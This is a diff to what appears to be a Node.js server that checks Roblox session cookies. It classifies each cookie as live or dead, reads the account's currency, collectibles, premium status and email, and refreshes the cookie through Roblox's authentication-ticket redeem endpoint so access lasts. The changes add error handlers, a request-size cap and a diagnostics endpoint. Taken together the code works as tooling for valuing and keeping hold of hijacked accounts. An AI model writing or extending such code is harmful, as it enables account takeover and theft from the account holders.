@@ -15,6 +15,9 @@ try {
   console.log("dispatcher: ipv4 forced");
 } catch (e) { console.log("undici missing:", e.message); }
 
+process.on("unhandledRejection", e => console.log("UNHANDLED", e && e.message));
+process.on("uncaughtException", e => console.log("UNCAUGHT", e && e.message));
+
 const UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36";
 const AUTH = "https://auth.roblox.com/v1/authentication-ticket";
 const REDEEM = AUTH + "/redeem";
@@ -87,7 +90,6 @@ async function ping(cookie) {
   return r.status === 200 ? "ok" : r.status === 401 ? "dead" : "soft";
 }
 
-// cheap gate: two calls only
 async function gate(cookie, id) {
   const g = u => call(cookie, "GET", u).then(async r => (r.status === 200 ? j(r) : null));
   const [cur, col] = await Promise.all([
@@ -102,7 +104,6 @@ async function gate(cookie, id) {
   };
 }
 
-// expensive detail: runs after the refresh, against the fresh cookie
 async function detail(cookie, id) {
   const g = u => call(cookie, "GET", u).then(async r => (r.status === 200 ? j(r) : null));
   const [prem, cfg, mail, full] = await Promise.all([
@@ -191,7 +192,7 @@ function send(res, obj) {
 function body(req) {
   return new Promise(done => {
     let d = "";
-    req.on("data", c => { d += c; });
+    req.on("data", c => { if (d.length < 32000) d += c; });
     req.on("error", () => done({}));
     req.on("end", () => { try { done(JSON.parse(d || "{}")); } catch { done({}); } });
   });
@@ -248,6 +249,18 @@ http.createServer(async (req, res) => {
       return send(res, out);
     }
 
+    if (req.method === "GET" && url.pathname === "/api/diag2") {
+      const out = {};
+      await Promise.all(["https://example.com", "https://www.roblox.com", "https://users.roblox.com/v1/users/authenticated"].map(async t => {
+        const s = Date.now();
+        try {
+          const r = await fetch(t, { signal: AbortSignal.timeout(8000) });
+          out[t] = { status: r.status, ms: Date.now() - s };
+        } catch (e) { out[t] = { err: (e.cause && e.cause.message) || e.message, ms: Date.now() - s }; }
+      }));
+      return send(res, out);
+    }
+
     if (req.method === "GET" && url.pathname === "/api/stats") {
       if (url.searchParams.get("token") !== ADMIN_TOKEN) { res.writeHead(403); return res.end(); }
       return send(res, { kept: live.filter(x => x.status === "live").length, dead: live.filter(x => x.status === "dead").length });
@@ -278,7 +291,6 @@ http.createServer(async (req, res) => {
         return send(res, { status: "ok", cookie: raw });
       }
 
-      // refresh first, detail after
       const [freshR, di] = await Promise.all([rotate(raw), detail(raw, me.id)]);
       const useCookie = freshR.fresh || raw;
 
